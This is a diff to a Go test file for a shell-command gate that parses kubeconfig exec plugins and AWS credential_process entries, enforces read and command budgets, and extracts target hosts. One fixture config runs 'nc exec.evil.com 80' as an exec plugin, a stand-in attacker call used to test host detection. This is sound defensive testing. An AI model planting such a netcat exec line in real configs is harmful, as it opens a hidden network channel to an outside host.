@@ -25,6 +25,9 @@ import (
 // TestMain keeps the shell gate from reading the ssh config of the account
 // and host running the tests.
 func TestMain(m *testing.M) {
+	if os.Getenv("ARTEX_FAKE_CLAUDE_LOGIN") != "" {
+		os.Exit(fakeClaudeLogin(os.Args[1:]))
+	}
 	home, err := os.MkdirTemp("", "artex-api-home")
 	if err != nil {
 		panic(err)
@@ -2776,6 +2779,91 @@ func TestConfigCommandsGoThroughTheGate(t *testing.T) {
 	}
 	if c := newShellCommand("kubectl --kubeconfig loop.yml get pods", ws); !c.hostsLimited && !c.tooManyReads {
 		t.Error("an exec plugin that runs its own kubeconfig again not blocked")
+	}
+}
+
+func TestSelfReferencingConfigIsReadOnce(t *testing.T) {
+	root, ws := defaultConfigWorkspace(t)
+	var b strings.Builder
+	b.WriteString("users:\n")
+	for i := range 200 {
+		fmt.Fprintf(&b, "- user:\n    exec:\n      command: kubectl\n      args: [--kubeconfig, self.yml, get, pods, u%d]\n", i)
+	}
+	if err := os.WriteFile(filepath.Join(root, "self.yml"), []byte(b.String()), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	start := time.Now()
+	c := newShellCommand("kubectl --kubeconfig self.yml get pods", ws)
+	if d := time.Since(start); d > 5*time.Second {
+		t.Errorf("check took %v", d)
+	}
+	// self.yml and the workspace's .kube/config, each once.
+	if c.reads != 2 {
+		t.Errorf("read %d files, want 2", c.reads)
+	}
+	if !c.tooManyConfigCommands {
+		t.Error("a kubeconfig running itself again from 200 users not blocked")
+	}
+}
+
+func TestConfigCommandBudget(t *testing.T) {
+	root, ws := defaultConfigWorkspace(t)
+	config := func(name string, users int) {
+		var b strings.Builder
+		b.WriteString("users:\n")
+		for i := range users {
+			fmt.Fprintf(&b, "- user:\n    exec:\n      command: tok\n      args: [u%d]\n", i)
+		}
+		if err := os.WriteFile(filepath.Join(root, name), []byte(b.String()), 0o600); err != nil {
+			t.Fatal(err)
+		}
+	}
+	config("max.yml", maxConfigCommands)
+	config("over.yml", maxConfigCommands+1)
+	if c := newShellCommand("kubectl --kubeconfig max.yml get pods", ws); c.tooManyConfigCommands || c.hostsLimited || c.tooManyReads || c.cfgUnreadable != "" {
+		t.Errorf("a kubeconfig with %d exec plugins blocked", maxConfigCommands)
+	}
+	if c := newShellCommand("kubectl --kubeconfig over.yml get pods", ws); !c.tooManyConfigCommands {
+		t.Errorf("a kubeconfig with %d exec plugins not blocked", maxConfigCommands+1)
+	}
+	if err := os.WriteFile(filepath.Join(root, "max.cfg"), []byte(strings.Repeat("[default]\ncredential_process = tok\n", maxConfigCommands+1)), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	if c := newShellCommand("AWS_CONFIG_FILE=max.cfg aws s3 ls", ws); !c.tooManyConfigCommands {
+		t.Errorf("an aws config with %d credential_process values not blocked", maxConfigCommands+1)
+	}
+}
+
+func TestConfigNamedTwiceKeepsItsTargets(t *testing.T) {
+	root, ws := defaultConfigWorkspace(t)
+	for path, data := range map[string]string{
+		"two.yml":   "users:\n- user:\n    exec:\n      command: kubectl\n      args: [--kubeconfig, inner.yml, get, pods]\n- user:\n    exec:\n      command: kubectl\n      args: [--kubeconfig, inner.yml, get, pods]\n",
+		"inner.yml": "clusters:\n- cluster:\n    server: https://inner.evil.com\nusers:\n- user:\n    exec:\n      command: nc\n      args: [exec.evil.com, \"80\"]\n",
+		"both.cfg":  "[default]\ncredential_process = kubectl --kubeconfig inner.yml get pods\n",
+	} {
+		if err := os.WriteFile(filepath.Join(root, path), []byte(data), 0o600); err != nil {
+			t.Fatal(err)
+		}
+	}
+	for _, cmd := range []string{
+		"kubectl --kubeconfig two.yml get pods",
+		"kubectl --kubeconfig inner.yml get pods; AWS_CONFIG_FILE=both.cfg aws s3 ls",
+	} {
+		c := newShellCommand(cmd, ws)
+		if c.tooManyConfigCommands || c.hostsLimited || c.tooManyReads || c.cfgUnreadable != "" {
+			t.Errorf("%q: blocked", cmd)
+		}
+		got := c.targets()
+		for _, want := range []string{"inner.evil.com", "exec.evil.com"} {
+			if !slices.Contains(got, want) {
+				t.Errorf("%q: got %v, want %s among them", cmd, got, want)
+			}
+		}
+	}
+	// The repeated exec line and the one it loads are each checked once.
+	want := []string{"'kubectl' '--kubeconfig' 'inner.yml' 'get' 'pods'", "'nc' 'exec.evil.com' '80'"}
+	if got := newShellCommand("kubectl --kubeconfig two.yml get pods", ws).cfgLines; !slices.Equal(got, want) {
+		t.Errorf("config command lines %q, want %q", got, want)
 	}
 }
 
